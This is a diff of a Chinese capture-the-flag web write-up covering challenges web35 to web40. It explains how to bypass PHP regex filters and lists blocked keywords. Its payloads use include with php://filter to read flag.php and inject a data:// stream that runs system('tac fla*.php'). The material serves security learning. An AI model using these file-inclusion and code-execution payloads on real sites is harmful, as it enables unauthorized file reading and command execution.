 &lt;li&gt;&lt;strong&gt;关键字&lt;/strong&gt;：&lt;code&gt;flag&lt;/code&gt;, &lt;code&gt;system&lt;/code&gt;, &lt;code&gt;php&lt;/code&gt;, &lt;code&gt;cat&lt;/code&gt;, &lt;code&gt;sort&lt;/code&gt;, &lt;code&gt;shell&lt;/code&gt;, &lt;code&gt;echo&lt;/code&gt;&lt;/li&gt;
 &lt;li&gt;&lt;strong&gt;特殊字符&lt;/strong&gt;：&lt;code&gt;.&lt;/code&gt; (点), &lt;code&gt; &lt;/code&gt; (空格), &lt;code&gt;'&lt;/code&gt; (单引号), `` &lt;code&gt;(反引号),&lt;/code&gt;;&lt;code&gt;(分号),&lt;/code&gt;(&lt;code&gt;(左括号),&lt;/code&gt;:&lt;code&gt;(冒号),&lt;/code&gt;&amp;quot;&lt;code&gt;(双引号),&lt;/code&gt;&amp;lt;&lt;code&gt;(小于号),&lt;/code&gt;=` (等于号)&lt;/li&gt;
 &lt;/ul&gt;
-&lt;h4 id="核心难点"&gt;核心难点
-&lt;/h4&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;禁用了括号 &lt;code&gt;(&lt;/code&gt;&lt;/strong&gt;：这意味着我们无法直接调用任何函数（如 &lt;code&gt;system()&lt;/code&gt; 或 &lt;code&gt;passthru()&lt;/code&gt;）。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;禁用了分号 &lt;code&gt;;&lt;/code&gt;&lt;/strong&gt;：这意味着我们只能执行一条语句，且不能使用传统的语句结束符。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;禁用了空格&lt;/strong&gt;：需要寻找替代符。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h4 id="解题思路利用-include-和伪协议"&gt;解题思路：利用 include 和伪协议
-&lt;/h4&gt;&lt;p&gt;由于禁用了括号，我们无法进行函数调用，但 PHP 中的 &lt;strong&gt;&lt;code&gt;include&lt;/code&gt;&lt;/strong&gt; 是一个&lt;strong&gt;语句&lt;/strong&gt;（language construct），它不需要括号即可运行。&lt;/p&gt;
-&lt;p&gt;我们可以利用 &lt;code&gt;include&lt;/code&gt; 配合 &lt;strong&gt;PHP 伪协议&lt;/strong&gt; 或者 &lt;strong&gt;通配符&lt;/strong&gt; 来绕过限制。&lt;/p&gt;
-&lt;h5 id="方案一利用-include-配合通配符推荐"&gt;方案一：利用 &lt;code&gt;include&lt;/code&gt; 配合通配符（推荐）
-&lt;/h5&gt;&lt;p&gt;在 PHP 中，如果开启了 &lt;code&gt;short_open_tag&lt;/code&gt;，我们可以通过 &lt;code&gt;include&lt;/code&gt; 包含一个包含通配符的文件路径。但在本题中，最巧妙的方法是利用 &lt;code&gt;include&lt;/code&gt; 包含 &lt;code&gt;/proc/self/fd/&lt;/code&gt; 下的文件或者利用临时文件，但在没括号的情况下，最简单的思路是：&lt;strong&gt;利用 PHP 标签绕过&lt;/strong&gt;。&lt;/p&gt;
-&lt;p&gt;由于禁用了许多关键字符，我们可以尝试使用 &lt;strong&gt;&lt;code&gt;?&amp;gt;&lt;/code&gt;&lt;/strong&gt; 来闭合当前的 PHP 标签，然后直接书写我们想执行的内容。&lt;/p&gt;
-&lt;h5 id="方案二利用取反异或绕过如果环境允许"&gt;方案二：利用取反/异或绕过（如果环境允许）
-&lt;/h5&gt;&lt;p&gt;通常用于绕过正则限制，但因为禁用了括号，这条路很难走通。&lt;/p&gt;
-&lt;h5 id="方案三利用-include-包含-post-数据"&gt;方案三：利用 &lt;code&gt;include&lt;/code&gt; 包含 POST 数据
-&lt;/h5&gt;&lt;p&gt;这是最常用的技巧。虽然 &lt;code&gt;c&lt;/code&gt; 被过滤了很多，但我们可以让 &lt;code&gt;c&lt;/code&gt; 执行 &lt;code&gt;include&lt;/code&gt; 某个外部来源。&lt;/p&gt;
-&lt;h4 id="payload-构造-1"&gt;Payload 构造：
-&lt;/h4&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
-&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
-&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
-&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
-&lt;td class="lntd"&gt;
-&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;?c=include$_GET[1]?&amp;gt;&amp;amp;1=php://filter/read=convert.base64-encode/resource=flag.php
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
-&lt;/div&gt;
-&lt;/div&gt;&lt;p&gt;&lt;strong&gt;逻辑解析：&lt;/strong&gt;&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;include$_GET[1]&lt;/code&gt;&lt;/strong&gt;：&lt;code&gt;include&lt;/code&gt; 不需要括号，且后面可以直接跟变量。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;?&amp;gt;&lt;/code&gt;&lt;/strong&gt;：用来替代分号 &lt;code&gt;;&lt;/code&gt;。在 PHP 中，结束标签 &lt;code&gt;?&amp;gt;&lt;/code&gt; 隐含了一个分号的作用。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;绕过空格&lt;/strong&gt;：由于空格被过滤，但在 &lt;code&gt;include&lt;/code&gt; 和变量之间，如果环境支持，有时可以不加空格或利用某些特殊编码。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;变量注入&lt;/strong&gt;：通过 &lt;code&gt;$_GET[1]&lt;/code&gt; 传入我们真正想执行的、带有敏感字符的 payload（如 &lt;code&gt;flag&lt;/code&gt;），因为 &lt;code&gt;preg_match&lt;/code&gt; 只检查变量 &lt;code&gt;c&lt;/code&gt;，不检查变量 &lt;code&gt;1&lt;/code&gt;。&lt;/li&gt;
-&lt;/ol&gt;
+&lt;h4 id="payload-2"&gt;Payload
+&lt;/h4&gt;&lt;p&gt;同33&lt;/p&gt;
 &lt;h3 id="web36"&gt;web36
-&lt;/h3&gt;&lt;h4 id="核心限制分析-1"&gt;核心限制分析
-&lt;/h4&gt;&lt;p&gt;正则表达式封锁了：&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;关键字&lt;/strong&gt;：&lt;code&gt;flag&lt;/code&gt;, &lt;code&gt;system&lt;/code&gt;, &lt;code&gt;php&lt;/code&gt;, &lt;code&gt;cat&lt;/code&gt;, &lt;code&gt;echo&lt;/code&gt; 等（无法直接执行系统命令或读取文件）。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;符号&lt;/strong&gt;：
-&lt;ul&gt;
-&lt;li&gt;&lt;code&gt;.&lt;/code&gt; (点) 和 &lt;code&gt;/&lt;/code&gt; (斜杠)：无法直接指定路径。&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;;&lt;/code&gt; (分号)：无法结束语句。&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;(&lt;/code&gt; 和 &lt;code&gt;)&lt;/code&gt; (括号)：&lt;strong&gt;最致命的限制&lt;/strong&gt;，这意味着无法调用任何函数（如 &lt;code&gt;system()&lt;/code&gt;）。&lt;/li&gt;
-&lt;li&gt;&lt;code&gt; &lt;/code&gt; (空格)：无法分隔命令。&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;'&lt;/code&gt; 和 &lt;code&gt;&amp;quot;&lt;/code&gt; (引号)：无法定义字符串。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;数字&lt;/strong&gt;：&lt;code&gt;0-9&lt;/code&gt; 全被封死。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h4 id="绕过思路利用-php-语言特性"&gt;绕过思路：利用 PHP 语言特性
-&lt;/h4&gt;&lt;p&gt;既然无法使用括号调用函数，我们必须利用 PHP 中的 &lt;strong&gt;语言结构 (Language Constructs)&lt;/strong&gt;。&lt;code&gt;include&lt;/code&gt; 就是一个不需要括号且能执行代码的语言结构。&lt;/p&gt;
-&lt;h5 id="1-配合通配符与-_get-数组"&gt;1. 配合通配符与 &lt;code&gt;$_GET&lt;/code&gt; 数组
-&lt;/h5&gt;&lt;p&gt;虽然 &lt;code&gt;c&lt;/code&gt; 受到了严格过滤，但我们可以引入一个新的参数（如 &lt;code&gt;a&lt;/code&gt;），而 &lt;code&gt;a&lt;/code&gt; 是不受过滤的。 PHP 允许使用 &lt;code&gt;$_GET{a}&lt;/code&gt;（花括号）来代替 &lt;code&gt;$_GET['a']&lt;/code&gt;（方括号），从而绕过对引号的限制。&lt;/p&gt;
-&lt;h5 id="2-利用-php-闭合标签"&gt;2. 利用 PHP 闭合标签
-&lt;/h5&gt;&lt;p&gt;由于分号 &lt;code&gt;;&lt;/code&gt; 被禁用，我们可以使用 PHP 的结束标签 &lt;code&gt;?&amp;gt;&lt;/code&gt; 来强制结束当前的 &lt;code&gt;eval&lt;/code&gt; 语句，这在 PHP 中具有替代分号的作用。&lt;/p&gt;
+&lt;/h3&gt;&lt;p&gt;比上一题多了&lt;strong&gt;数字&lt;/strong&gt;：&lt;code&gt;0-9&lt;/code&gt; 全被封死。&lt;/p&gt;
 &lt;h4 id="最终-payload-构造"&gt;最终 Payload 构造
 &lt;/h4&gt;&lt;p&gt;我们可以利用 &lt;code&gt;include&lt;/code&gt; 包含一个由另一个参数传入的伪协议流。&lt;/p&gt;
 &lt;p&gt;Payload 示例：&lt;/p&gt;
@@ -571,23 +560,24 @@
 &lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
 &lt;/div&gt;
 &lt;/div&gt;&lt;p&gt;&lt;strong&gt;逻辑解析：&lt;/strong&gt;&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;c=include$_GET{a}?&amp;gt;&lt;/code&gt;&lt;/strong&gt;：
-&lt;ul&gt;
-&lt;li&gt;没有使用括号、分号、空格或数字，完全绕过了正则。&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;include&lt;/code&gt; 后面直接跟变量在 PHP 中是合法的。&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;?&amp;gt;&lt;/code&gt; 代替了分号。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;&amp;amp;a=...&lt;/code&gt;&lt;/strong&gt;：
+&lt;p&gt;&lt;strong&gt;&lt;code&gt;&amp;amp;a=...&lt;/code&gt;&lt;/strong&gt;：&lt;/p&gt;
 &lt;ul&gt;
 &lt;li&gt;后端脚本只检查 &lt;code&gt;$_GET['c']&lt;/code&gt;，不检查 &lt;code&gt;$_GET['a']&lt;/code&gt;。&lt;/li&gt;
 &lt;li&gt;我们在 &lt;code&gt;a&lt;/code&gt; 中构造完整的读取逻辑：利用 &lt;code&gt;php://filter&lt;/code&gt; 将 &lt;code&gt;flag.php&lt;/code&gt; 的内容转为 Base64 编码输出（直接包含 &lt;code&gt;.php&lt;/code&gt; 文件会被执行而看不到源码，所以需要编码）。&lt;/li&gt;
 &lt;/ul&gt;
-&lt;/li&gt;
-&lt;/ol&gt;
 &lt;h3 id="web37"&gt;web37
-&lt;/h3&gt;&lt;h4 id="核心代码审计"&gt;核心代码审计
+&lt;/h3&gt;&lt;p&gt;尝试&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;?c=include$_GET[1]?&amp;gt;&amp;amp;1=php://filter/convert.base64-encode/resource=flag.php
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;但是没有回显&lt;/p&gt;
+&lt;p&gt;错误：&lt;code&gt;include($c)&lt;/code&gt; 中 &lt;code&gt;$c&lt;/code&gt; 是作为&lt;strong&gt;文件路径&lt;/strong&gt;传入的，不是 PHP 代码。PHP 会尝试打开一个名为 &lt;code&gt;include\n$_GET[1]?&amp;gt;&lt;/code&gt; 的文件，当然不存在。&lt;/p&gt;
+&lt;h4 id="核心代码审计"&gt;核心代码审计
 &lt;/h4&gt;&lt;ul&gt;
 &lt;li&gt;&lt;strong&gt;&lt;code&gt;error_reporting(0);&lt;/code&gt;&lt;/strong&gt;: 屏蔽所有报错信息。这意味着即使包含失败，页面也不会显示路径错误或权限错误，增加了盲测的难度。&lt;/li&gt;
 &lt;li&gt;&lt;strong&gt;&lt;code&gt;if(!preg_match(&amp;quot;/flag/i&amp;quot;, $c))&lt;/code&gt;&lt;/strong&gt;:
@@ -600,7 +590,7 @@
 &lt;li&gt;&lt;strong&gt;&lt;code&gt;include($c);&lt;/code&gt;&lt;/strong&gt;: 漏洞触发点。PHP 会尝试将被包含文件作为 PHP 脚本执行。&lt;/li&gt;
 &lt;li&gt;&lt;strong&gt;&lt;code&gt;echo $flag;&lt;/code&gt;&lt;/strong&gt;: 关键点。注意，这个 &lt;code&gt;echo&lt;/code&gt; 在 &lt;code&gt;include&lt;/code&gt; 之后。这意味着只要 &lt;code&gt;flag.php&lt;/code&gt; 被成功包含，其中定义的 &lt;code&gt;$flag&lt;/code&gt; 变量就会进入当前作用域，并被这行代码打印出来。&lt;/li&gt;
 &lt;/ul&gt;
-&lt;h4 id="payload-1"&gt;payload
+&lt;h4 id="payload-3"&gt;payload
 &lt;/h4&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
 &lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
 &lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
@@ -661,24 +651,8 @@
 &lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
 &lt;/div&gt;
 &lt;/div&gt;&lt;h3 id="web39"&gt;web39
-&lt;/h3&gt;&lt;p&gt;&lt;strong&gt;&lt;code&gt;$c = $_GET['c'];&lt;/code&gt;&lt;/strong&gt;：从 URL 参数 &lt;code&gt;c&lt;/code&gt; 获取输入。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;&lt;code&gt;if(!preg_match(&amp;quot;/flag/i&amp;quot;, $c))&lt;/code&gt;&lt;/strong&gt;：&lt;strong&gt;第一道防线&lt;/strong&gt;。正则表达式检查输入中是否含有 &lt;code&gt;flag&lt;/code&gt;（不区分大小写）。如果你的输入里有这四个字母，直接出局。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;&lt;code&gt;include($c.&amp;quot;.php&amp;quot;);&lt;/code&gt;&lt;/strong&gt;：&lt;strong&gt;核心漏洞点 &amp;amp; 第二道防线&lt;/strong&gt;。&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;这里存在文件包含漏洞（LFI）。&lt;/li&gt;
-&lt;li&gt;它强制在你的输入后面加上 &lt;code&gt;.php&lt;/code&gt; 后缀。这意味着如果你直接输入 &lt;code&gt;index&lt;/code&gt;，它会包含 &lt;code&gt;index.php&lt;/code&gt;。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;&lt;strong&gt;目标：&lt;/strong&gt; 读取 &lt;code&gt;flag.php&lt;/code&gt; 的内容。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;挑战：&lt;/strong&gt; 不能输入 &lt;code&gt;flag&lt;/code&gt;，且要处理掉尾部的 &lt;code&gt;.php&lt;/code&gt;。&lt;/p&gt;
-&lt;p&gt;为了绕过上述限制，我们使用 &lt;strong&gt;&lt;code&gt;data://&lt;/code&gt; 协议&lt;/strong&gt;。它允许我们将输入的数据当作“文件内容”让 PHP 去解析执行。&lt;/p&gt;
-&lt;p&gt;步骤一：绕过 &lt;code&gt;flag&lt;/code&gt; 关键字过滤&lt;/p&gt;
-&lt;p&gt;由于正则只检查变量 &lt;code&gt;$c&lt;/code&gt; 的内容，我们不能直接写 &lt;code&gt;flag.php&lt;/code&gt;。&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;技巧：使用通配符&lt;/strong&gt;。在 Linux Shell 指令中，&lt;code&gt;*&lt;/code&gt; 可以匹配任意字符。&lt;/li&gt;
-&lt;li&gt;我们将 &lt;code&gt;flag.php&lt;/code&gt; 写成 &lt;code&gt;fla*.php&lt;/code&gt; 或 &lt;code&gt;f*&lt;/code&gt;。这样在匹配正则时，字符串里没有 &lt;code&gt;flag&lt;/code&gt;，可以成功绕过。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;步骤二：处理强制添加的 &lt;code&gt;.php&lt;/code&gt; 后缀&lt;/p&gt;
-&lt;p&gt;题目代码是 &lt;code&gt;include($c.&amp;quot;.php&amp;quot;)&lt;/code&gt;。&lt;/p&gt;
+&lt;/h3&gt;&lt;p&gt;&lt;strong&gt;&lt;code&gt;include($c.&amp;quot;.php&amp;quot;);&lt;/code&gt;&lt;/strong&gt;：&lt;/p&gt;
+&lt;p&gt;它强制在你的输入后面加上 &lt;code&gt;.php&lt;/code&gt; 后缀。这意味着如果你直接输入 &lt;code&gt;index&lt;/code&gt;，它会包含 &lt;code&gt;index.php&lt;/code&gt;。&lt;/p&gt;
 &lt;ul&gt;
 &lt;li&gt;如果你输入 &lt;code&gt;?c=data://text/plain,&amp;lt;?php phpinfo(); ?&amp;gt;&lt;/code&gt;&lt;/li&gt;
 &lt;li&gt;最终包含的语句变成了：&lt;code&gt;include(&amp;quot;data://text/plain,&amp;lt;?php phpinfo(); ?&amp;gt;.php&amp;quot;)&lt;/code&gt;&lt;/li&gt;
@@ -693,20 +667,7 @@
 &lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;?c=data://text/plain,&amp;lt;?php system(&amp;#34;tac fla*.php&amp;#34;)?&amp;gt;
 &lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
 &lt;/div&gt;
-&lt;/div&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;注入参数&lt;/strong&gt;： URL 变为 &lt;code&gt;index.php?c=data://text/plain,&amp;lt;?php system(&amp;quot;tac fla*.php&amp;quot;)?&amp;gt;&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;正则校验&lt;/strong&gt;： &lt;code&gt;preg_match&lt;/code&gt; 检查字符串 &lt;code&gt;data://text/plain,&amp;lt;?php system(&amp;quot;tac fla*.php&amp;quot;)?&amp;gt;&lt;/code&gt;。 由于使用的是 &lt;code&gt;fla*&lt;/code&gt;，字符串中不包含完整的 &lt;code&gt;flag&lt;/code&gt;，&lt;strong&gt;校验通过&lt;/strong&gt;。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;代码拼接&lt;/strong&gt;： PHP 执行 &lt;code&gt;include&lt;/code&gt; 语句： &lt;code&gt;include(&amp;quot;data://text/plain,&amp;lt;?php system(&amp;quot;tac fla*.php&amp;quot;)?&amp;gt;.php&amp;quot;);&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;伪协议解析&lt;/strong&gt;： PHP 解释器读取 &lt;code&gt;data://&lt;/code&gt; 流中的内容：
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;代码部分&lt;/strong&gt;：&lt;code&gt;&amp;lt;?php system(&amp;quot;tac fla*.php&amp;quot;)?&amp;gt;&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;命令执行&lt;/strong&gt;：&lt;code&gt;system&lt;/code&gt; 调用系统 Shell。&lt;code&gt;tac&lt;/code&gt; 命令反向读取文件（常用于绕过对 &lt;code&gt;cat&lt;/code&gt; 的过滤，且效果一致）。&lt;code&gt;fla*.php&lt;/code&gt; 被 Shell 解析为 &lt;code&gt;flag.php&lt;/code&gt;。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;执行结果&lt;/strong&gt;：&lt;code&gt;flag.php&lt;/code&gt; 的内容被打印到页面源码中。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;后续忽略&lt;/strong&gt;： 最后的 &lt;code&gt;.php&lt;/code&gt; 位于 &lt;code&gt;?&amp;gt;&lt;/code&gt; 之后，PHP 引擎将其视为纯文本直接输出，不影响代码逻辑。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h3 id="web40"&gt;web40
+&lt;/div&gt;&lt;h3 id="web40"&gt;web40
 &lt;/h3&gt;&lt;h4 id="第一步确认环境与注入点"&gt;第一步：确认环境与注入点
 &lt;/h4&gt;&lt;p&gt;打开题目页面，看到源码。首先确认变量 &lt;code&gt;c&lt;/code&gt; 是通过 GET 方式传入的。&lt;/p&gt;
 &lt;ul&gt;
